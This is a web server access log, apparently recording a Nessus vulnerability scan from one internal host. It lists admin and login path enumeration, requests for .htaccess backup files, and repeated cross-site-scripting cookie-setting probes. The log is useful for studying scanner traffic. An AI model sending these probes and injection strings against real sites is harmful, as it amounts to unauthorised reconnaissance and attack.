+2026-12-14 18:10:32,545 INFO 10.96.24.24 - "GET /ui/login/ HTTP/1.1" 404 -
+2026-12-14 18:10:32,645 INFO 10.96.24.24 - "GET /my.policy HTTP/1.1" 404 -
+2026-12-14 18:10:32,838 INFO 10.96.24.24 - "GET /eonapi/getAuthenticationStatus HTTP/1.1" 404 -
+2026-12-14 18:10:32,845 INFO 10.96.24.24 - code 400, message Bad HTTP/0.9 request type ('\x16\x03\x01\x02\x00\x01\x00\x01ü\x03\x03j\x81Ãâ\x90?é3a¨´¶\x83\x8e\x98bò~E2¸\x01î\x16w\x17')
+2026-12-14 18:10:32,845 INFO 10.96.24.24 - "  üjÃâ?é3a¨´¶bò~E2¸îwè¨­  ÈÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-14 18:10:33,036 INFO 10.96.24.24 - code 400, message Bad HTTP/0.9 request type ('\x16\x03\x01\x02\x00\x01\x00\x01ü\x03\x03×~A')
+2026-12-14 18:10:33,036 INFO 10.96.24.24 - "  ü×~ATmNzqÈKE$0fÝg>IG©Ãt6«àà%  ÈÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-14 18:10:33,437 INFO 10.96.24.24 - "GET /login.web HTTP/1.1" 404 -
+2026-12-14 18:10:33,444 INFO 10.96.24.24 - "GET /? HTTP/1.1" 200 -
+2026-12-14 18:10:33,535 INFO 10.96.24.24 - "POST /spipe?Source=nessus HTTP/1.0" 404 -
+2026-12-14 18:10:33,547 INFO 10.96.24.24 - "GET /niet155378277.php4 HTTP/1.1" 404 -
+2026-12-14 18:10:34,137 INFO 10.96.24.24 - "GET /PUBLIC/ADMIN/INDEX.HTM HTTP/1.1" 404 -
+2026-12-14 18:10:34,143 INFO 10.96.24.24 - "GET /RSAarcher/Default.aspx HTTP/1.1" 404 -
+2026-12-14 18:10:34,144 INFO 10.96.24.24 - "GET /SE/appInfo.xml HTTP/1.1" 404 -
+2026-12-14 18:10:34,243 INFO 10.96.24.24 - "GET /dtlt/home.html HTTP/1.1" 404 -
+2026-12-14 18:10:34,244 INFO 10.96.24.24 - "GET /SE/EMC_SE.swf HTTP/1.1" 404 -
+2026-12-14 18:10:34,245 INFO 10.96.24.24 - "GET /RSAarcher/Default.asp HTTP/1.1" 404 -
+2026-12-14 18:10:34,438 INFO 10.96.24.24 - "GET /niet1259815802.php5 HTTP/1.1" 404 -
+2026-12-14 18:10:34,636 INFO 10.96.24.24 - "GET /SE/EMC_SE.swf HTTP/1.1" 404 -
+2026-12-14 18:10:35,246 INFO 10.96.24.24 - "GET /IPCamDesc.xml HTTP/1.1" 404 -
+2026-12-14 18:10:35,436 INFO 10.96.24.24 - "GET /desktop/ HTTP/1.1" 404 -
+2026-12-14 18:10:35,644 INFO 10.96.24.24 - "POST /cgi-bin/mainfunction.cgi HTTP/1.1" 404 -
+2026-12-14 18:10:35,838 INFO 10.96.24.24 - "GET /web/ HTTP/1.1" 404 -
+2026-12-14 18:10:35,937 INFO 10.96.24.24 - "GET /094t6Iaf.ashx HTTP/1.1" 404 -
+2026-12-14 18:10:35,953 INFO 10.96.24.24 - "GET /oZlKdYmg.ashx HTTP/1.1" 404 -
+2026-12-14 18:10:36,038 INFO 10.96.24.24 - "GET /niet460486989.php6 HTTP/1.1" 404 -
+2026-12-14 18:10:36,250 INFO 10.96.24.24 - "GET /7vPE58iA.aspx HTTP/1.1" 404 -
+2026-12-14 18:10:36,253 INFO 10.96.24.24 - "GET /cWHgs7Kz.aspx HTTP/1.1" 404 -
+2026-12-14 18:10:36,340 INFO 10.96.24.24 - "GET /QBCs0mCn.asmx HTTP/1.1" 404 -
+2026-12-14 18:10:36,341 INFO 10.96.24.24 - "GET /user/login HTTP/1.1" 404 -
+2026-12-14 18:10:36,344 INFO 10.96.24.24 - "GET /SMVbSnr2.asmx HTTP/1.1" 404 -
+2026-12-14 18:10:36,436 INFO 10.96.24.24 - "GET /hQFQJWrF.rem HTTP/1.1" 404 -
+2026-12-14 18:10:36,636 INFO 10.96.24.24 - "GET /syslog.htm HTTP/1.1" 404 -
+2026-12-14 18:10:36,641 INFO 10.96.24.24 - "GET /probe/probeInfo HTTP/1.1" 404 -
+2026-12-14 18:10:36,746 INFO 10.96.24.24 - "GET /niet1058165355.cfm HTTP/1.1" 404 -
+2026-12-14 18:10:36,951 INFO 10.96.24.24 - "GET /zzrDlxyV.soap HTTP/1.1" 404 -
+2026-12-14 18:10:37,336 INFO 10.96.24.24 - "GET /js/webcfg.js HTTP/1.1" 404 -
+2026-12-14 18:10:37,437 INFO 10.96.24.24 - "GET /cgi-bin/admin HTTP/1.1" 404 -
+2026-12-14 18:10:37,744 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:37,846 INFO 10.96.24.24 - "GET /QUizubml.aspx HTTP/1.1" 404 -
+2026-12-14 18:10:37,942 INFO 10.96.24.24 - "OPTIONS * HTTP/1.1" 204 -
+2026-12-14 18:10:38,036 INFO 10.96.24.24 - "GET /devinfo.xml HTTP/1.1" 404 -
+2026-12-14 18:10:38,436 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:38,442 INFO 10.96.24.24 - "GET /cgi-bin/com5.pl HTTP/1.1" 404 -
+2026-12-14 18:10:38,454 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:38,735 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:38,839 INFO 10.96.24.24 - code 505, message Invalid HTTP version (2.0)
+2026-12-14 18:10:38,840 INFO 10.96.24.24 - "GET /api HTTP/1.1" 404 -
+2026-12-14 18:10:38,840 INFO 10.96.24.24 - "PRI * HTTP/2.0" 505 -
+2026-12-14 18:10:38,950 INFO 10.96.24.24 - code 400, message Bad request version ("`H|\x96-\x7fÔPýâäoy\x00\x00ÈÀ,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À")
+2026-12-14 18:10:38,950 INFO 10.96.24.24 - "  üú>RÔ¨®(6ôtP`H|-ÔPýâäoy  ÈÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-14 18:10:39,149 INFO 10.96.24.24 - "POST /storageevent/CompellentStorageEventServices HTTP/1.1" 404 -
+2026-12-14 18:10:39,340 INFO 10.96.24.24 - "GET /common/about.php HTTP/1.1" 404 -
+2026-12-14 18:10:39,542 INFO 10.96.24.24 - "GET /servlet/UDataArea?plugin=com.dell.oma.webplugins.AboutWebPlugin HTTP/1.1" 404 -
+2026-12-14 18:10:39,637 INFO 10.96.24.24 - "GET /about HTTP/1.1" 404 -
+2026-12-14 18:10:39,649 INFO 10.96.24.24 - "GET /ddem/rest/auth/info HTTP/1.1" 404 -
+2026-12-14 18:10:39,743 INFO 10.96.24.24 - "GET /UDataArea?plugin=com.dell.oma.webplugins.AboutWebPlugin HTTP/1.1" 404 -
+2026-12-14 18:10:39,836 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:40,337 INFO 10.96.24.24 - "GET /Loginhandler/Login HTTP/1.1" 404 -
+2026-12-14 18:10:40,338 INFO 10.96.24.24 - "GET /management/login HTTP/1.1" 404 -
+2026-12-14 18:10:40,447 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:40,447 INFO 10.96.24.24 - "GET /devinfo?area=notice|net|version HTTP/1.1" 404 -
+2026-12-14 18:10:40,647 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:41,036 INFO 10.96.24.24 - "GET /ayefeaturesconvert.js HTTP/1.1" 404 -
+2026-12-14 18:10:41,245 INFO 10.96.24.24 - "GET /CVS/Entries HTTP/1.1" 404 -
+2026-12-14 18:10:41,343 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:41,436 INFO 10.96.24.24 - "GET /crossdomain.xml HTTP/1.1" 404 -
+2026-12-14 18:10:41,445 INFO 10.96.24.24 - "GET /index.html?urlmaskfilter=<script>foo</script> HTTP/1.1" 200 -
+2026-12-14 18:10:41,546 INFO 10.96.24.24 - "GET /<script>foo</script> HTTP/1.1" 404 -
+2026-12-14 18:10:41,736 INFO 10.96.24.24 - "GET /rest-service/reviews-v1/versionInfo HTTP/1.1" 404 -
+2026-12-14 18:10:41,841 INFO 10.96.24.24 - "GET /servlet/webacc?User.lang=<script>foo</script> HTTP/1.1" 404 -
+2026-12-14 18:10:42,637 INFO 10.96.24.24 - "POST /api/login/ HTTP/1.1" 404 -
+2026-12-14 18:10:42,643 INFO 10.96.24.24 - "GET /k44uz5v0.asp?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:42,645 INFO 10.96.24.24 - "GET /ConsoleHelp/default.jsp HTTP/1.1" 404 -
+2026-12-14 18:10:42,646 INFO 10.96.24.24 - "GET /cld/ HTTP/1.1" 404 -
+2026-12-14 18:10:43,039 INFO 10.96.24.24 - "GET /cgi-bin/admin.cgi HTTP/1.1" 404 -
+2026-12-14 18:10:43,341 INFO 10.96.24.24 - "GET /k44uz5v0.asp?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:10:43,447 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:43,536 INFO 10.96.24.24 - "GET /CFIDE/administrator/settings/version.cfm HTTP/1.1" 404 -
+2026-12-14 18:10:43,539 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:43,843 INFO 10.96.24.24 - "GET /k44uz5v0.aspx?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:44,037 INFO 10.96.24.24 - "GET /cmf/login HTTP/1.1" 404 -
+2026-12-14 18:10:44,137 INFO 10.96.24.24 - "GET /clientaccesspolicy.xml HTTP/1.1" 404 -
+2026-12-14 18:10:44,143 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:44,246 INFO 10.96.24.24 - "GET /k44uz5v0.pl?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:44,449 INFO 10.96.24.24 - "GET /Director HTTP/1.1" 404 -
+2026-12-14 18:10:44,638 INFO 10.96.24.24 - "GET /login HTTP/1.1" 404 -
+2026-12-14 18:10:44,748 INFO 10.96.24.24 - "GET /k44uz5v0.pl?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:10:44,752 INFO 10.96.24.24 - "GET /DesktopDirector HTTP/1.1" 404 -
+2026-12-14 18:10:44,752 INFO 10.96.24.24 - "GET /vpn/ HTTP/1.1" 404 -
+2026-12-14 18:10:44,944 INFO 10.96.24.24 - "GET /client/ HTTP/1.1" 404 -
+2026-12-14 18:10:45,041 INFO 10.96.24.24 - "GET /k44uz5v0.cgi?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:45,048 INFO 10.96.24.24 - "GET /ControllerWeb/ HTTP/1.1" 404 -
+2026-12-14 18:10:45,050 INFO 10.96.24.24 - "GET /login?redirects=10 HTTP/1.1" 404 -
+2026-12-14 18:10:45,249 INFO 10.96.24.24 - "GET /vsmc.html HTTP/1.1" 404 -
+2026-12-14 18:10:45,335 INFO 10.96.24.24 - "GET /k44uz5v0.cgi?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:10:45,840 INFO 10.96.24.24 - "GET /app/ui/login.jsp HTTP/1.1" 404 -
+2026-12-14 18:10:45,844 INFO 10.96.24.24 - "GET /ui/faces/Login.xhtml HTTP/1.1" 404 -
+2026-12-14 18:10:45,940 INFO 10.96.24.24 - "GET /k44uz5v0.exe?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:45,947 INFO 10.96.24.24 - "GET /login HTTP/1.1" 404 -
+2026-12-14 18:10:46,044 INFO 10.96.24.24 - "GET /index.html HTTP/1.1" 200 -
+2026-12-14 18:10:46,044 INFO 10.96.24.24 - "GET /system.xml HTTP/1.1" 404 -
+2026-12-14 18:10:46,055 INFO 10.96.24.24 - "GET /k44uz5v0.exe?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:10:46,248 INFO 10.96.24.24 - "GET /getxml HTTP/1.1" 404 -
+2026-12-14 18:10:46,847 INFO 10.96.24.24 - "GET /login.html HTTP/1.1" 404 -
+2026-12-14 18:10:47,037 INFO 10.96.24.24 - "GET /k44uz5v0.cfm?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:47,152 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:47,235 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:47,440 INFO 10.96.24.24 - "GET /k44uz5v0.cfm?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:10:47,536 INFO 10.96.24.24 - "GET /login?redirects=10 HTTP/1.1" 404 -
+2026-12-14 18:10:47,545 INFO 10.96.24.24 - "GET /cwhp/CSMSDesktop/about.jsp HTTP/1.1" 404 -
+2026-12-14 18:10:47,554 INFO 10.96.24.24 - "GET /lang_pack/EN.js HTTP/1.1" 404 -
+2026-12-14 18:10:47,842 INFO 10.96.24.24 - "GET /k44uz5v0.html?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:47,944 INFO 10.96.24.24 - "GET /CSCOnm/servlet/login/login.jsp HTTP/1.1" 404 -
+2026-12-14 18:10:48,135 INFO 10.96.24.24 - "GET http://10.64.199.11:8765/authentication/login/ HTTP/1.1" 404 -
+2026-12-14 18:10:48,139 INFO 10.96.24.24 - "GET /login.jsp HTTP/1.1" 404 -
+2026-12-14 18:10:48,235 INFO 10.96.24.24 - "GET /k44uz5v0.html?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:10:48,346 INFO 10.96.24.24 - "GET /CSCOnm/servlet/login/login.jsp HTTP/1.1" 404 -
+2026-12-14 18:10:48,442 INFO 10.96.24.24 - "GET /about.jsp HTTP/1.1" 404 -
+2026-12-14 18:10:48,542 INFO 10.96.24.24 - "GET /api/config/class/guis HTTP/1.1" 404 -
+2026-12-14 18:10:48,648 INFO 10.96.24.24 - "GET /k44uz5v0.jsp?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:48,836 INFO 10.96.24.24 - "GET /cgi-bin/admin.pl HTTP/1.1" 404 -
+2026-12-14 18:10:48,836 INFO 10.96.24.24 - "GET /admin/login.jsp HTTP/1.1" 404 -
+2026-12-14 18:10:48,945 INFO 10.96.24.24 - "GET /restconf HTTP/1.1" 404 -
+2026-12-14 18:10:49,042 INFO 10.96.24.24 - "GET /webui/ HTTP/1.1" 404 -
+2026-12-14 18:10:49,236 INFO 10.96.24.24 - "GET /k44uz5v0.php?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:49,351 INFO 10.96.24.24 - "GET /login.html HTTP/1.1" 404 -
+2026-12-14 18:10:49,743 INFO 10.96.24.24 - "GET /login?redirects=10 HTTP/1.1" 404 -
+2026-12-14 18:10:50,038 INFO 10.96.24.24 - "GET /k44uz5v0.php?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:10:50,044 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:50,144 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:50,346 INFO 10.96.24.24 - "GET /admin/public/index.html HTTP/1.1" 404 -
+2026-12-14 18:10:50,352 INFO 10.96.24.24 - "GET /k44uz5v0.php3?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:50,637 INFO 10.96.24.24 - "GET /csamc52/webadmin?page=invalid&type=browser HTTP/1.1" 404 -
+2026-12-14 18:10:50,648 INFO 10.96.24.24 - "GET /login.html HTTP/1.1" 404 -
+2026-12-14 18:10:50,648 INFO 10.96.24.24 - "GET /k44uz5v0.php3?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:10:50,651 INFO 10.96.24.24 - "GET /+CSCOE+/logon.html HTTP/1.1" 404 -
+2026-12-14 18:10:51,036 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:51,641 INFO 10.96.24.24 - "GET /k44uz5v0.cfc?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:51,845 INFO 10.96.24.24 - "GET /nls/ApplicationProperties-en.json HTTP/1.1" 404 -
+2026-12-14 18:10:51,845 INFO 10.96.24.24 - "GET /securecgi-bin/CSUserCGI.exe?ver HTTP/1.1" 404 -
+2026-12-14 18:10:52,249 INFO 10.96.24.24 - code 400, message Bad request version ('Ö\x98r;¤\x02Ñw\x8fö\x1b;ä*\x9d4ùêë\x06\x1b1")JiÛ\x04/ó²U\x00Ö\x13\x02\x13\x03\x13\x01\x13\x04\x13\x05À,À0\x00£\x00\x9fÌ©Ì¨ÌªÀ\xadÀ\x9fÀ]ÀaÀWÀS\x00§À+À/\x00¢\x00\x9eÀ¬À\x9eÀ\\À`ÀVÀR\x00¦À¯À®À£À¢À$À(\x00k\x00jÀsÀw\x00Ä\x00Ã\x00m\x00ÅÀ#À\'\x00g\x00@ÀrÀv\x00¾\x00½\x00l\x00¿À')
+2026-12-14 18:10:52,249 INFO 10.96.24.24 - " .òõm×ÉéÊ¹\/W;×\?·´Ì  Ör;¤Ñwö;ä*4ùêë1")JiÛ/ó²U ÖÀ,À0 £ Ì©Ì¨ÌªÀ­ÀÀ]ÀaÀWÀS §À+À/ ¢ À¬ÀÀ\À`ÀVÀR ¦À¯À®À£À¢À$À( k jÀsÀw Ä Ã m ÅÀ#À' g @ÀrÀv ¾ ½ l ¿À" 400 -
+2026-12-14 18:10:52,336 INFO 10.96.24.24 - "GET /k44uz5v0.cfc?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:10:52,441 INFO 10.96.24.24 - "GET /securecgi-bin/CSUserCGI.exe?Init+0 HTTP/1.1" 404 -
+2026-12-14 18:10:52,636 INFO 10.96.24.24 - "GET /changelog HTTP/1.1" 404 -
+2026-12-14 18:10:52,936 INFO 10.96.24.24 - "GET /k44uz5v0.nsf?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:52,942 INFO 10.96.24.24 - "GET /version HTTP/1.1" 404 -
+2026-12-14 18:10:53,047 INFO 10.96.24.24 - "GET /version HTTP/1.1" 404 -
+2026-12-14 18:10:53,338 INFO 10.96.24.24 - "GET /Login.aspx HTTP/1.1" 404 -
+2026-12-14 18:10:53,651 INFO 10.96.24.24 - "GET /k44uz5v0.nsf?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:10:53,654 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:53,838 INFO 10.96.24.24 - "GET /admin/ HTTP/1.1" 404 -
+2026-12-14 18:10:53,842 INFO 10.96.24.24 - "GET /cacti HTTP/1.1" 404 -
+2026-12-14 18:10:53,947 INFO 10.96.24.24 - "GET /k44uz5v0.dll?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:54,244 INFO 10.96.24.24 - "GET /MM/ HTTP/1.1" 404 -
+2026-12-14 18:10:54,245 INFO 10.96.24.24 - "GET /cgi-bin/administrator HTTP/1.1" 404 -
+2026-12-14 18:10:54,350 INFO 10.96.24.24 - "GET /login.html HTTP/1.1" 404 -
+2026-12-14 18:10:54,739 INFO 10.96.24.24 - "GET /k44uz5v0.dll?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:10:54,846 INFO 10.96.24.24 - "GET /%NETHOOD%/ HTTP/1.1" 404 -
+2026-12-14 18:10:55,436 INFO 10.96.24.24 - "GET /nosuchfile-1162699144-1379074992.jsp HTTP/1.1" 404 -
+2026-12-14 18:10:55,445 INFO 10.96.24.24 - "GET /webapps/login/index.html HTTP/1.1" 404 -
+2026-12-14 18:10:55,641 INFO 10.96.24.24 - "GET /k44uz5v0.fts?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:55,836 INFO 10.96.24.24 - "GET /self_upgrade.html HTTP/1.1" 404 -
+2026-12-14 18:10:56,340 INFO 10.96.24.24 - "GET /webct/about.jsp HTTP/1.1" 404 -
+2026-12-14 18:10:56,641 INFO 10.96.24.24 - "GET /k44uz5v0.fts?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:10:56,848 INFO 10.96.24.24 - "GET /WS2020/Default.aspx HTTP/1.1" 404 -
+2026-12-14 18:10:57,137 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:57,146 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:10:57,337 INFO 10.96.24.24 - "GET /k44uz5v0.jspa?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:57,438 INFO 10.96.24.24 - "GET /WS2021/Default.aspx HTTP/1.1" 404 -
+2026-12-14 18:10:58,354 INFO 10.96.24.24 - "GET /login HTTP/1.1" 404 -
+2026-12-14 18:10:58,536 INFO 10.96.24.24 - "GET /k44uz5v0.jspa?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:10:58,638 INFO 10.96.24.24 - "GET /WS2022/Default.aspx HTTP/1.1" 404 -
+2026-12-14 18:10:58,640 INFO 10.96.24.24 - "GET /cgi-mod/index.cgi HTTP/1.1" 404 -
+2026-12-14 18:10:58,844 INFO 10.96.24.24 - "GET /k44uz5v0.kspx?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:10:58,846 INFO 10.96.24.24 - "GET /WS2023/Default.aspx HTTP/1.1" 404 -
+2026-12-14 18:10:58,941 INFO 10.96.24.24 - "GET /header.php HTTP/1.1" 404 -
+2026-12-14 18:10:59,136 INFO 10.96.24.24 - "GET /cgi-bin/index.cgi HTTP/1.1" 404 -
+2026-12-14 18:10:59,240 INFO 10.96.24.24 - "GET /k44uz5v0.kspx?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:10:59,255 INFO 10.96.24.24 - "GET /.htaccess.old HTTP/1.1" 404 -
+2026-12-14 18:10:59,543 INFO 10.96.24.24 - "GET /login HTTP/1.1" 404 -
+2026-12-14 18:11:00,041 INFO 10.96.24.24 - "GET /k44uz5v0.mscgi?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:11:00,043 INFO 10.96.24.24 - "GET /cgi-bin/administrator.cgi HTTP/1.1" 404 -
+2026-12-14 18:11:00,143 INFO 10.96.24.24 - "GET /cgi-bin/kvm.cgi?&file=login HTTP/1.1" 404 -
+2026-12-14 18:11:00,236 INFO 10.96.24.24 - "GET /.htaccess.bak HTTP/1.1" 404 -
+2026-12-14 18:11:00,536 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:00,546 INFO 10.96.24.24 - "GET /k44uz5v0.mscgi?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:11:00,554 INFO 10.96.24.24 - "GET /.htaccess~ HTTP/1.1" 404 -
+2026-12-14 18:11:00,642 INFO 10.96.24.24 - "GET /snmx-cgi/fxm.exe HTTP/1.1" 404 -
+2026-12-14 18:11:00,743 INFO 10.96.24.24 - "GET /k44uz5v0.do?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:11:00,743 INFO 10.96.24.24 - "GET /api/hpe-restapi.json HTTP/1.1" 404 -
+2026-12-14 18:11:00,961 INFO 10.96.24.24 - "GET /.htaccess.copy HTTP/1.1" 404 -
+2026-12-14 18:11:01,143 INFO 10.96.24.24 - "GET /k44uz5v0.do?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:11:01,144 INFO 10.96.24.24 - "GET /jscripts/app.js HTTP/1.1" 404 -
+2026-12-14 18:11:01,144 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:01,146 INFO 10.96.24.24 - "GET /.htaccess.tmp HTTP/1.1" 404 -
+2026-12-14 18:11:01,543 INFO 10.96.24.24 - "GET /..htaccess.swp HTTP/1.1" 404 -
+2026-12-14 18:11:01,545 INFO 10.96.24.24 - "GET /k44uz5v0.htm?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:11:01,545 INFO 10.96.24.24 - "POST /portal/rest/system/getVersionInfo HTTP/1.1" 404 -
+2026-12-14 18:11:01,546 INFO 10.96.24.24 - "GET /web/#/login HTTP/1.1" 404 -
+2026-12-14 18:11:01,642 INFO 10.96.24.24 - "GET /.htaccess.1 HTTP/1.1" 404 -
+2026-12-14 18:11:01,646 INFO 10.96.24.24 - "GET /k44uz5v0.htm?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:11:02,246 INFO 10.96.24.24 - "GET /.htaccess.~1~ HTTP/1.1" 404 -
+2026-12-14 18:11:02,347 INFO 10.96.24.24 - "GET /k44uz5v0.idc?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:11:02,348 INFO 10.96.24.24 - "GET /platform-ui/ HTTP/1.1" 404 -
+2026-12-14 18:11:02,447 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:02,538 INFO 10.96.24.24 - "GET /management/ HTTP/1.1" 404 -
+2026-12-14 18:11:02,744 INFO 10.96.24.24 - "GET /k44uz5v0.idc?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:11:02,746 INFO 10.96.24.24 - "GET /arcgis/rest/info?f=json HTTP/1.1" 404 -
+2026-12-14 18:11:03,341 INFO 10.96.24.24 - "GET /server-info HTTP/1.1" 404 -
+2026-12-14 18:11:03,541 INFO 10.96.24.24 - "GET /index.html HTTP/1.1" 200 -
+2026-12-14 18:11:03,542 INFO 10.96.24.24 - "GET /k44uz5v0.x?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:11:03,641 INFO 10.96.24.24 - "GET /login/ HTTP/1.1" 404 -
+2026-12-14 18:11:03,839 INFO 10.96.24.24 - "GET /k44uz5v0.x?<meta%20http-equiv=Set-Cookie%20content=%22testcgqq=1716%22> HTTP/1.1" 404 -
+2026-12-14 18:11:03,946 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:04,046 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:04,137 INFO 10.96.24.24 - "GET /roller-ui/login.rol HTTP/1.1" 404 -
+2026-12-14 18:11:04,140 INFO 10.96.24.24 - "GET /<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:11:04,748 INFO 10.96.24.24 - "GET /pluto/portal/ HTTP/1.1" 404 -
+2026-12-14 18:11:04,749 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:04,836 INFO 10.96.24.24 - "GET /nifi/ HTTP/1.1" 404 -
+2026-12-14 18:11:04,840 INFO 10.96.24.24 - "GET <script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 404 -
+2026-12-14 18:11:05,336 INFO 10.96.24.24 - "GET /?<script>document.cookie=%22testcgqq=1716;%22</script> HTTP/1.1" 200 -
+2026-12-14 18:11:05,337 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
+2026-12-14 18:11:05,338 INFO 10.96.24.24 - "GET / HTTP/1.1" 200 -
